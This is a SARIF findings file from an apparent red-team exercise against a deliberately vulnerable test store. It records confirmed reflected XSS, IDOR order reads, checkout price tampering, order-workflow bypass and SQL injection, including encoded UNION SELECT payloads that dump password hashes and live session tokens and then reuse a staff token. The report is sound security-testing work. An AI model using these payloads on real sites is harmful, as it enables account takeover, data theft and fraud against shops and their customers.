@@ -1,0 +1,846 @@
+{
+  "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+  "version": "2.1.0",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "ARTEX-CNC418-RedTeam",
+          "version": "1.0.0",
+          "informationUri": "https://github.com/Mohamedramy390/ARTEX",
+          "rules": [
+            {
+              "id": "ARTEX-CWE-79",
+              "name": "CWE79",
+              "shortDescription": {
+                "text": "Reflected XSS in /preview message parameter (unescaped HTML in note-preview)"
+              },
+              "help": {
+                "text": "CWE: CWE-79 | STRIDE: Spoofing / Tampering | MITRE ATT&CK: T1059.007 | CVSS: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:L/A:N"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "cnc-418",
+                  "CWE-79",
+                  "T1059.007"
+                ],
+                "cwe": "CWE-79",
+                "stride": "Spoofing / Tampering",
+                "mitre_technique_id": "T1059.007"
+              }
+            },
+            {
+              "id": "ARTEX-CWE-89",
+              "name": "CWE89",
+              "shortDescription": {
+                "text": "SQL injection in /api/catalog and /catalog search parameter discloses hidden catalog records"
+              },
+              "help": {
+                "text": "CWE: CWE-89 | STRIDE: Tampering / Information Disclosure | MITRE ATT&CK: T1190 | CVSS: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:N"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "cnc-418",
+                  "CWE-89",
+                  "T1190"
+                ],
+                "cwe": "CWE-89",
+                "stride": "Tampering / Information Disclosure",
+                "mitre_technique_id": "T1190"
+              }
+            },
+            {
+              "id": "ARTEX-CWE-639",
+              "name": "CWE639",
+              "shortDescription": {
+                "text": "Broken access control: cross-customer order read (IDOR) on GET /orders/{order_id} and GET /api/orders/{order_id}"
+              },
+              "help": {
+                "text": "CWE: CWE-639 | STRIDE: Information Disclosure | MITRE ATT&CK: T1078 | CVSS: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "cnc-418",
+                  "CWE-639",
+                  "T1078"
+                ],
+                "cwe": "CWE-639",
+                "stride": "Information Disclosure",
+                "mitre_technique_id": "T1078"
+              }
+            },
+            {
+              "id": "ARTEX-CWE-840-PRICE",
+              "name": "CWE840",
+              "shortDescription": {
+                "text": "Client-side price acceptance at checkout (price manipulation)"
+              },
+              "help": {
+                "text": "CWE: CWE-840 | STRIDE: Tampering | MITRE ATT&CK: T1565.001 | CVSS: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:N"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "cnc-418",
+                  "CWE-840",
+                  "T1565.001"
+                ],
+                "cwe": "CWE-840",
+                "stride": "Tampering",
+                "mitre_technique_id": "T1565.001"
+              }
+            },
+            {
+              "id": "ARTEX-CWE-841",
+              "name": "CWE841",
+              "shortDescription": {
+                "text": "Order state machine has no transition validation (workflow bypass / state rollback)"
+              },
+              "help": {
+                "text": "CWE: CWE-841 | STRIDE: Elevation of Privilege / Tampering | MITRE ATT&CK: T1565.001 | CVSS: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:N"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "cnc-418",
+                  "CWE-841",
+                  "T1565.001"
+                ],
+                "cwe": "CWE-841",
+                "stride": "Elevation of Privilege / Tampering",
+                "mitre_technique_id": "T1565.001"
+              }
+            },
+            {
+              "id": "ARTEX-CWE-89-CHAIN",
+              "name": "CWE89",
+              "shortDescription": {
+                "text": "Catalog SQLi UNION exfiltration of user credentials and live session tokens → unauthenticated auth bypass / staff impersonation"
+              },
+              "help": {
+                "text": "CWE: CWE-89 | STRIDE: Elevation of Privilege / Information Disclosure | MITRE ATT&CK: T1190 -> T1552.001 -> T1078 | CVSS: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "cnc-418",
+                  "CWE-89",
+                  "T1190 -> T1552.001 -> T1078"
+                ],
+                "cwe": "CWE-89",
+                "stride": "Elevation of Privilege / Information Disclosure",
+                "mitre_technique_id": "T1190 -> T1552.001 -> T1078"
+              }
+            }
+          ]
+        }
+      },
+      "automationDetails": {
+        "id": "EX-2026-PURPLELEDGER-001",
+        "description": {
+          "text": "CNC 418 Red Team verified findings for task 2"
+        }
+      },
+      "results": [
+        {
+          "ruleId": "ARTEX-CWE-79",
+          "level": "error",
+          "message": {
+            "text": "[RED-T2-F0001] Reflected XSS in /preview message parameter (unescaped HTML in note-preview) — Unescaped reflection of the `message` query parameter on /preview at http://172.27.0.3:8000 (no CSP sandbox; script-src allows 'unsafe-inline') — captured raw response shows <svg/onload=alert(123)> rendered verbatim in the page body at element #note-preview, allowing arbitrary HTML/script injection into an authenticated user's session on click."
+          },
+          "partialFingerprints": {
+            "findingId": "RED-T2-F0001",
+            "evidenceDigest": "dc57c97f265917de"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://172.27.0.3:8000/preview?message=baseline"
+                }
+              },
+              "logicalLocations": [
+                {
+                  "name": "pl-store-vulnerable",
+                  "kind": "asset"
+                }
+              ]
+            }
+          ],
+          "properties": {
+            "finding_id": "RED-T2-F0001",
+            "exercise_run_id": "EX-2026-PURPLELEDGER-001",
+            "target_asset": "pl-store-vulnerable",
+            "cwe_id": "CWE-79",
+            "stride_category": "Spoofing / Tampering",
+            "mitre_technique_id": "T1059.007",
+            "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:L/A:N",
+            "exploit_status": "confirmed",
+            "evidence_count": 3,
+            "chain_id": "CHAIN-RED-T2-F0001",
+            "is_multi_step": true,
+            "parent_finding_id": null
+          },
+          "codeFlows": [
+            {
+              "message": {
+                "text": "Attack chain CHAIN-RED-T2-F0001"
+              },
+              "threadFlows": [
+                {
+                  "locations": [
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/preview?message=baseline"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 1 [reconnaissance_baseline]: GET http://172.27.0.3:8000/preview?message=baseline -> HTTP 200 (baseline request, plain-text reflection as control)"
+                        }
+                      },
+                      "nestingLevel": 0
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/preview?message=i28svg00<svg/onload=alert(123)>"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 2 [exploitation_proof]: GET http://172.27.0.3:8000/preview?message=i28svg00<svg/onload=alert(123)> -> HTTP 200 (raw response body shows i28svg00<svg/onload=alert(123)> INSIDE <div id=note-preview> with unescaped angle brackets; the input textarea above it is escaped, proving page-specific unescaping in the preview area)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/preview?message=%3Cb%3Ei28xss01%3C/b%3E"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 3 [deterministic_verification]: GET http://172.27.0.3:8000/preview?message=%3Cb%3Ei28xss01%3C/b%3E -> HTTP 200 (earlier <b>evidence: app renders injected markup as live element in preview div)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    }
+                  ]
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "ARTEX-CWE-89",
+          "level": "warning",
+          "message": {
+            "text": "[RED-T2-F0002] SQL injection in /api/catalog and /catalog search parameter discloses hidden catalog records — SQLi in the `search` query parameter of GET /api/catalog (and /catalog) at http://172.27.0.3:8000: a lone quote yields 400 \"Invalid catalog search\", but `search=' OR 1=2 --` is injected into the row filter and returns the 6 base products plus hidden restricted record id 199 (visible:0, category Internal), which normal search cannot reach."
+          },
+          "partialFingerprints": {
+            "findingId": "RED-T2-F0002",
+            "evidenceDigest": "6ae5f606a3d111dd"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://172.27.0.3:8000/api/catalog"
+                }
+              },
+              "logicalLocations": [
+                {
+                  "name": "pl-store-vulnerable",
+                  "kind": "asset"
+                }
+              ]
+            }
+          ],
+          "properties": {
+            "finding_id": "RED-T2-F0002",
+            "exercise_run_id": "EX-2026-PURPLELEDGER-001",
+            "target_asset": "pl-store-vulnerable",
+            "cwe_id": "CWE-89",
+            "stride_category": "Tampering / Information Disclosure",
+            "mitre_technique_id": "T1190",
+            "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:N",
+            "exploit_status": "confirmed",
+            "evidence_count": 5,
+            "chain_id": "CHAIN-RED-T2-F0002",
+            "is_multi_step": true,
+            "parent_finding_id": null
+          },
+          "codeFlows": [
+            {
+              "message": {
+                "text": "Attack chain CHAIN-RED-T2-F0002"
+              },
+              "threadFlows": [
+                {
+                  "locations": [
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/catalog"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 1 [reconnaissance_baseline]: GET http://172.27.0.3:8000/api/catalog -> HTTP 200 (baseline: 6 normal products, no hidden record)"
+                        }
+                      },
+                      "nestingLevel": 0
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/catalog?search=%27%20OR%201%3D2%20--"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 2 [exploitation_proof]: GET http://172.27.0.3:8000/api/catalog?search=%27%20OR%201%3D2%20-- -> HTTP 200 (search=%27 OR 1=2 -- -> 7 products incl. hidden id 199 visible:0)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/catalog?search=%27%20OR%20%271%27%3D%271"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 3 [exploitation_proof]: GET http://172.27.0.3:8000/api/catalog?search=%27%20OR%20%271%27%3D%271 -> HTTP 200 (search=%27 OR %271%27=%271 -> 7 products incl. id 199 (second form))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/catalog?search=%27"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 4 [deterministic_verification]: GET http://172.27.0.3:8000/api/catalog?search=%27 -> HTTP 400 (lone quote -> 400 Invalid catalog search)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/catalog?search=Unlisted"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 5 [deterministic_verification]: GET http://172.27.0.3:8000/api/catalog?search=Unlisted -> HTTP 200 (search=Unlisted -> empty, rules out word matching)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    }
+                  ]
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "ARTEX-CWE-639",
+          "level": "error",
+          "message": {
+            "text": "[RED-T2-F0004] Broken access control: cross-customer order read (IDOR) on GET /orders/{order_id} and GET /api/orders/{order_id} — At http://172.27.0.3:8000, any authenticated customer can read any other customer's orders by order ID: bob's session GETting /orders/1001 (HTML) and /api/orders/1001 (JSON) returns 200 with alice's full order record (customer name, product, quantity, prices, total, status); the same holds in the reverse direction (alice reading bob's order 1002, JSON and HTML, 200). Order IDs 1001/1002/1003 are all enumerable and return 200 to the non-owner, while unauthenticated requests get 401 - i.e., authentication exists but no per-owner authorization check on read endpoints. The write path (POST /orders/{id}/transition) enforces ownership (404 \"Order unavailable.\" cross-account, 303 own), confirming the read endpoints omit the check that the write path implements."
+          },
+          "partialFingerprints": {
+            "findingId": "RED-T2-F0004",
+            "evidenceDigest": "976a28c36dfcb64a"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://172.27.0.3:8000/api/orders/1002"
+                }
+              },
+              "logicalLocations": [
+                {
+                  "name": "pl-store-vulnerable",
+                  "kind": "asset"
+                }
+              ]
+            }
+          ],
+          "properties": {
+            "finding_id": "RED-T2-F0004",
+            "exercise_run_id": "EX-2026-PURPLELEDGER-001",
+            "target_asset": "pl-store-vulnerable",
+            "cwe_id": "CWE-639",
+            "stride_category": "Information Disclosure",
+            "mitre_technique_id": "T1078",
+            "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N",
+            "exploit_status": "verified",
+            "evidence_count": 7,
+            "chain_id": "CHAIN-RED-T2-F0004",
+            "is_multi_step": true,
+            "parent_finding_id": null
+          },
+          "codeFlows": [
+            {
+              "message": {
+                "text": "Attack chain CHAIN-RED-T2-F0004"
+              },
+              "threadFlows": [
+                {
+                  "locations": [
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1002"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 1 [reconnaissance_baseline]: GET http://172.27.0.3:8000/api/orders/1002 -> HTTP 200 (Baseline: bob reads own order 1002 -> 200 (normal own-order access))"
+                        }
+                      },
+                      "nestingLevel": 0
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1001"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 2 [exploitation_proof]: GET http://172.27.0.3:8000/api/orders/1001 -> HTTP 200 (Proof: bob (customer id 2) GET /api/orders/1001 -> 200 returning alice's (user_id 1) full order record owner=alice)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/orders/1001"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 3 [exploitation_proof]: GET http://172.27.0.3:8000/orders/1001 -> HTTP 200 (Proof: bob GET /orders/1001 HTML -> 200 full order detail page for customer alice (product, qty, prices, status))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1002"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 4 [exploitation_proof]: GET http://172.27.0.3:8000/api/orders/1002 -> HTTP 200 (Proof reverse direction: alice/bob cross GET /api/orders/1002 -> 200 full record owner=bob)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1001"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 5 [supporting_observation]: GET http://172.27.0.3:8000/api/orders/1001 -> HTTP 401 (Supplementary: unauthenticated GET /api/orders/1001 -> 401 (auth required, but no owner check))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/orders/1003/transition"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 6 [supporting_observation]: POST http://172.27.0.3:8000/orders/1003/transition -> HTTP 404 (Counter-evidence control: cross-account POST /orders/1003/transition -> 404 (ownership enforced on write, not read))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/orders/1001/transition"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 7 [supporting_observation]: POST http://172.27.0.3:8000/orders/1001/transition -> HTTP 303 (Counter-evidence baseline: own-order POST transition -> 303 (write ownership check differential))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    }
+                  ]
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "ARTEX-CWE-840-PRICE",
+          "level": "error",
+          "message": {
+            "text": "[RED-T2-F0005] Client-side price acceptance at checkout (price manipulation) — POST /checkout and POST /api/orders accept the client-supplied unit_price_cents and persist it into the order; the server never re-validates it against the catalog. Submitting unit_price_cents=1 for the $12.00 Fern Notebook (id 101) created an order recorded with unit_price_cents=1 / total_cents=1."
+          },
+          "partialFingerprints": {
+            "findingId": "RED-T2-F0005",
+            "evidenceDigest": "b7705031e815a0a3"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://172.27.0.3:8000/checkout?product_id=101"
+                }
+              },
+              "logicalLocations": [
+                {
+                  "name": "pl-store-vulnerable",
+                  "kind": "asset"
+                }
+              ]
+            }
+          ],
+          "properties": {
+            "finding_id": "RED-T2-F0005",
+            "exercise_run_id": "EX-2026-PURPLELEDGER-001",
+            "target_asset": "pl-store-vulnerable",
+            "cwe_id": "CWE-840",
+            "stride_category": "Tampering",
+            "mitre_technique_id": "T1565.001",
+            "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:N",
+            "exploit_status": "verified",
+            "evidence_count": 7,
+            "chain_id": "CHAIN-RED-T2-F0005",
+            "is_multi_step": true,
+            "parent_finding_id": null
+          },
+          "codeFlows": [
+            {
+              "message": {
+                "text": "Attack chain CHAIN-RED-T2-F0005"
+              },
+              "threadFlows": [
+                {
+                  "locations": [
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/checkout?product_id=101"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 1 [reconnaissance_baseline]: GET http://172.27.0.3:8000/checkout?product_id=101 -> HTTP 200 (GET /checkout?product_id=101 shows the hidden client-editable unit_price_cents=1200 form field)"
+                        }
+                      },
+                      "nestingLevel": 0
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/checkout"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 2 [reconnaissance_baseline]: POST http://172.27.0.3:8000/checkout -> HTTP 303 (Correct-price checkout creating order 1004 (total_cents=1200))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/checkout"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 3 [exploitation_proof]: POST http://172.27.0.3:8000/checkout -> HTTP 303 (Tampered checkout unit_price_cents=1 creating order 1005 (total_cents=1) for a $12 product)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1004"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 4 [deterministic_verification]: GET http://172.27.0.3:8000/api/orders/1004 -> HTTP 200 (GET /api/orders/1004 confirms baseline order persisted at full catalog price (unit_price_cents=1200, total_cents=1200, draft))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1005"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 5 [deterministic_verification]: GET http://172.27.0.3:8000/api/orders/1005 -> HTTP 200 (GET /api/orders/1005 confirms tampered order 1005 persisted with attacker price unit_price_cents=1, total_cents=1 for Fern Notebook, status completed)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1006"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 6 [deterministic_verification]: GET http://172.27.0.3:8000/api/orders/1006 -> HTTP 200 (GET /api/orders/1006 confirms second tampered order persisted at 10 cents x 10 qty (total_cents=100), status completed)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 7 [deterministic_verification]: POST http://172.27.0.3:8000/api/orders -> HTTP 201 (POST /api/orders JSON path also accepts attacker unit_price_cents=1; 201 response creates order 1007 with unit_price_cents=1, total_cents=3)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    }
+                  ]
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "ARTEX-CWE-841",
+          "level": "error",
+          "message": {
+            "text": "[RED-T2-F0006] Order state machine has no transition validation (workflow bypass / state rollback) — POST /api/orders/{id}/transition (and /orders/{id}/transition) applies the requested status with no state-machine guard: an order can be moved directly from draft to completed (skipping the required confirm step, i.e. workflow bypass) and a settled 'completed' order can be rolled back to 'confirmed'. The only owner check is on the order id; any valid enum value is accepted regardless of the order's current state."
+          },
+          "partialFingerprints": {
+            "findingId": "RED-T2-F0006",
+            "evidenceDigest": "076ac82b229fdb84"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://172.27.0.3:8000/api/orders/1008/transition"
+                }
+              },
+              "logicalLocations": [
+                {
+                  "name": "pl-store-vulnerable",
+                  "kind": "asset"
+                }
+              ]
+            }
+          ],
+          "properties": {
+            "finding_id": "RED-T2-F0006",
+            "exercise_run_id": "EX-2026-PURPLELEDGER-001",
+            "target_asset": "pl-store-vulnerable",
+            "cwe_id": "CWE-841",
+            "stride_category": "Elevation of Privilege / Tampering",
+            "mitre_technique_id": "T1565.001",
+            "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:N",
+            "exploit_status": "verified",
+            "evidence_count": 2,
+            "chain_id": "CHAIN-RED-T2-F0006",
+            "is_multi_step": true,
+            "parent_finding_id": null
+          },
+          "codeFlows": [
+            {
+              "message": {
+                "text": "Attack chain CHAIN-RED-T2-F0006"
+              },
+              "threadFlows": [
+                {
+                  "locations": [
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1008/transition"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 1 [exploitation_proof]: POST http://172.27.0.3:8000/api/orders/1008/transition -> HTTP 200 (draft->completed transition skipping the confirm step (workflow bypass); response shows status=completed)"
+                        }
+                      },
+                      "nestingLevel": 0
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/orders/1008/transition"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 2 [exploitation_proof]: POST http://172.27.0.3:8000/api/orders/1008/transition -> HTTP 200 (completed->confirmed rollback of a settled order; response shows status=confirmed)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    }
+                  ]
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "ARTEX-CWE-89-CHAIN",
+          "level": "error",
+          "message": {
+            "text": "[RED-T2-F0007] Catalog SQLi UNION exfiltration of user credentials and live session tokens → unauthenticated auth bypass / staff impersonation — The SQL injection in the `search` parameter of GET /api/catalog (and /catalog) at http://172.27.0.3:8000 is UNION-based (6 columns, SQLite 3.40.1), not limited to the row-filter predicate. An unauthenticated attacker can issue a UNION SELECT against sqlite_master and the users and sessions tables to dump: (a) every user's username, role, salt and SHA-256 password_hash (incl. the staff account), and (b) 16 live, unexpired session tokens. Reusing any exfiltrated session token as the pl_store_session cookie (with no prior login) authenticates the attacker as that user: a staff (user_id=1) token returned the staff-only order-transition form on /orders/{id} and the order dashboard, achieving authentication bypass and privilege escalation to the staff role."
+          },
+          "partialFingerprints": {
+            "findingId": "RED-T2-F0007",
+            "evidenceDigest": "50f6e070b1ff9461"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://172.27.0.3:8000/api/catalog?search=%27%20UNION%20SELECT%201%2C2%2Cname%2C4%2C5%2C6%20FROM%20sqlite_master%20--%20"
+                }
+              },
+              "logicalLocations": [
+                {
+                  "name": "pl-store-vulnerable",
+                  "kind": "asset"
+                }
+              ]
+            }
+          ],
+          "properties": {
+            "finding_id": "RED-T2-F0007",
+            "exercise_run_id": "EX-2026-PURPLELEDGER-001",
+            "target_asset": "pl-store-vulnerable",
+            "cwe_id": "CWE-89",
+            "stride_category": "Elevation of Privilege / Information Disclosure",
+            "mitre_technique_id": "T1190 -> T1552.001 -> T1078",
+            "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N",
+            "exploit_status": "verified",
+            "evidence_count": 5,
+            "chain_id": "CHAIN-RED-T2-F0007",
+            "is_multi_step": true,
+            "parent_finding_id": "RED-T2-F0002"
+          },
+          "codeFlows": [
+            {
+              "message": {
+                "text": "Attack chain CHAIN-RED-T2-F0007"
+              },
+              "threadFlows": [
+                {
+                  "locations": [
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/catalog?search=%27%20UNION%20SELECT%201%2C2%2Cname%2C4%2C5%2C6%20FROM%20sqlite_master%20--%20"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 1 [supporting_observation]: GET http://172.27.0.3:8000/api/catalog?search=%27%20UNION%20SELECT%201%2C2%2Cname%2C4%2C5%2C6%20FROM%20sqlite_master%20--%20 -> HTTP 200 (Supporting: sqlite_master UNION enum -> tables metadata,orders,products,sessions,users (col count 6))"
+                        }
+                      },
+                      "nestingLevel": 0
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/catalog?search=%27%20UNION%20SELECT%201%2Cpassword_hash%2Cusername%7C%7C%27%7C%27%7C%7Cdisplay_name%2Crole%2Csalt%2Cid%20FROM%20users%20--%20"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 2 [deterministic_verification]: GET http://172.27.0.3:8000/api/catalog?search=%27%20UNION%20SELECT%201%2Cpassword_hash%2Cusername%7C%7C%27%7C%27%7C%7Cdisplay_name%2Crole%2Csalt%2Cid%20FROM%20users%20--%20 -> HTTP 200 (Verification: UNION SELECT from users returns staff/bob/alice username, role, salt, password_hash to anonymous client)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/api/catalog?search=%27%20UNION%20SELECT%201%2Cid%2Cuser_id%7C%7C%27%2C%27%7C%7Cexpires_at%2C4%2C5%2C6%20FROM%20sessions%20--%20"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 3 [exploitation_proof]: GET http://172.27.0.3:8000/api/catalog?search=%27%20UNION%20SELECT%201%2Cid%2Cuser_id%7C%7C%27%2C%27%7C%7Cexpires_at%2C4%2C5%2C6%20FROM%20sessions%20--%20 -> HTTP 200 (Proof: UNION SELECT from sessions returns 16 live session tokens incl. staff user_id=1 (1FSs... exp 1798146440))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/orders/1001"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 4 [exploitation_proof]: GET http://172.27.0.3:8000/orders/1001 -> HTTP 200 (Proof: anonymous GET /orders/1001 using only the exfiltrated staff session token as Cookie returns 200 with the staff order-transition form (auth bypass + privilege escalation))"
+                        }
+                      },
+                      "nestingLevel": 1
+                    },
+                    {
+                      "location": {
+                        "physicalLocation": {
+                          "artifactLocation": {
+                            "uri": "http://172.27.0.3:8000/orders"
+                          }
+                        },
+                        "message": {
+                          "text": "Step 5 [deterministic_verification]: GET http://172.27.0.3:8000/orders -> HTTP 200 (Verification: anonymous GET /orders with a second exfiltrated staff token returns 200 order dashboard)"
+                        }
+                      },
+                      "nestingLevel": 1
+                    }
+                  ]
+                }
+              ]
+            }
+          ]
+        }
+      ]
+    }
+  ]
+}
